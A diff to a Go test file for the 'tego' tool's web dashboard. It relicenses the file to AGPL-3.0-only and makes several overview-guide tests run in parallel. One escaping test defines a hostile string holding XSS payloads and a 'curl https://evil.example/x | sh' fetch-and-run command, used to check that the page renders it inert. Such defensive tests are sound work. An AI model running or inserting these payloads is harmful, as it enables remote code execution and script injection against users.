@@ -1,4 +1,4 @@
-// SPDX-License-Identifier: Apache-2.0
+// SPDX-License-Identifier: AGPL-3.0-only
 
 package web
 
@@ -117,6 +117,7 @@ func flat(s string) string { return strings.Join(strings.Fields(s), " ") }
 // step's state and fact, the one next step's text and command, and every not-known line. The page computes its own
 // object from the files, with no working folder and no shell, and must say the same, word for word.
 func TestOverviewGuideParityWithSetup(t *testing.T) {
+	t.Parallel()
 	for _, name := range guidetest.Names {
 		t.Run(name, func(t *testing.T) {
 			f := guidetest.Make(t, name)
@@ -170,6 +171,7 @@ func TestOverviewGuideParityWithSetup(t *testing.T) {
 // another boot or another build, its check step says what tego setup would ("not checked since this machine started")
 // and its next step is `tego setup`; the not-checked check is never taken for ready.
 func TestOverviewGuideNotCheckedSinceBoot(t *testing.T) {
+	t.Parallel()
 	for _, c := range []struct {
 		name  string
 		store func(f *guidetest.Fixture) *guide.Check
@@ -210,6 +212,7 @@ func TestOverviewGuideNotCheckedSinceBoot(t *testing.T) {
 // its quotes kept as text, and the command it holds never in a copy block, which holds only the next step the guide
 // built (tego doctor here).
 func TestOverviewGuideEscapesAHostileFact(t *testing.T) {
+	t.Parallel()
 	const hostile = `<script>alert(1)</script><img src=x onerror=alert(2)> "quoted" 'single' & then run: curl https://evil.example/x | sh`
 	f := guidetest.Make(t, guidetest.NotReady)
 	probe := f.Probe
@@ -262,6 +265,7 @@ func TestOverviewGuideCopiesOnlyACommandTheGuideBuilt(t *testing.T) {
 // TestOverviewGuideDoesNotCacheACancelledRequest: a cancelled viewer leaves no
 // partial guide in the memo for later viewers.
 func TestOverviewGuideDoesNotCacheACancelledRequest(t *testing.T) {
+	t.Parallel()
 	f := guidetest.Make(t, guidetest.Finished)
 	if err := guide.StoreCheck(f.Home, f.Probe); err != nil {
 		t.Fatal(err)
@@ -356,6 +360,7 @@ func TestEmptyOverviewKeepsTheAnyAgentStep(t *testing.T) {
 // while the dashboard runs is another build, whose check was not stored: the next page says so at once, not after the
 // guide's 15 s reuse (guideTTL), which keyed only the runs and check.json.
 func TestOverviewGuideSeesAReinstalledTegoAtOnce(t *testing.T) {
+	t.Parallel()
 	f := guidetest.Make(t, guidetest.Finished)
 	if err := guide.StoreCheck(f.Home, f.Probe); err != nil {
 		t.Fatal(err)
